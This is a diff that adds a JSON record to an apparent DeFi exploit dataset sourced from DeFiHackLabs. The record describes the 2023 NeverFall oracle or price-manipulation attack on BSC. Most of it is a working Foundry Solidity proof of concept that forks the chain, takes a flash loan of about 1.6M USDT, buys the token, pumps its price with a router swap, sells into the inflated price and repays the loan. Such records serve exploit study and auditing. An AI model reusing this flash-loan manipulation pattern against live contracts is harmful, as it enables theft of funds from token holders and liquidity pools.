@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230503_neverfall",
+  "slug": "neverfall_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "NeverFall",
+  "attack_date": "2023-05-03",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "NeverFall - Price Manipulation - Lost: ~74K - Lost: ~74K",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n/*\n@Analysis\nhttps://twitter.com/BeosinAlert/status/1653619782317662211\n@TX\nhttps://bscscan.com/tx/0xccf513fa8a8ed762487a0dcfa54aa65c74285de1bc517bd68dbafa2813e4b7cb*/\n\ninterface INeverFall {\n    function buy(\n        uint256 amountU\n    ) external returns (uint256);\n    function sell(\n        uint256 amount\n    ) external returns (uint256);\n}\n\ncontract ContractTest is Test {\n    address neverFall = 0x5ABDe8B434133C98c36F4B21476791D95D888bF5;\n    address router = 0x10ED43C718714eb63d5aA57B78B54704E256024E;\n    address creator = 0x051d6a5f987e4fc53B458eC4f88A104356E6995a;\n    address busd_usdt_pool = 0x7EFaEf62fDdCCa950418312c6C91Aef321375A00;\n    address usdt = 0x55d398326f99059fF775485246999027B3197955;\n    address payable pancakeRouter = payable(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 27_863_178 - 1);\n    }\n\n    function testExploit() public {\n        uint256 flashLoanAmount = 1_600_000 * 1e18;\n        IUniswapV2Pair(busd_usdt_pool).swap(flashLoanAmount, 0, address(this), new bytes(1));\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        uint256 usdtBalance = IERC20(usdt).balanceOf(address(this));\n        IERC20(usdt).approve(neverFall, type(uint256).max);\n        IERC20(usdt).approve(router, type(uint256).max);\n        // buy neverfall\n        INeverFall(neverFall).buy(200_000 * 1e18);\n        bscSwap(usdt, neverFall, 1_400_000 * 1e18);\n        // sell neverfall\n        INeverFall(neverFall).sell(75_500_000 * 1e18);\n\n        IERC20(usdt).transfer(msg.sender, usdtBalance + usdtBalance * 30 / 10_000);\n        emit log_named_decimal_uint(\"[After Attacks]  Attacker usdt balance\", IERC20(usdt).balanceOf(address(this)), 18);\n    }\n\n    function bscSwap(address tokenFrom, address tokenTo, uint256 amount) internal {\n        IERC20(tokenFrom).approve(pancakeRouter, type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = tokenFrom;\n        path[1] = tokenTo;\n        IUniswapV2Router(pancakeRouter).swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            amount, 0, path, creator, block.timestamp\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-05/NeverFall_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~74K"
+  }
+}
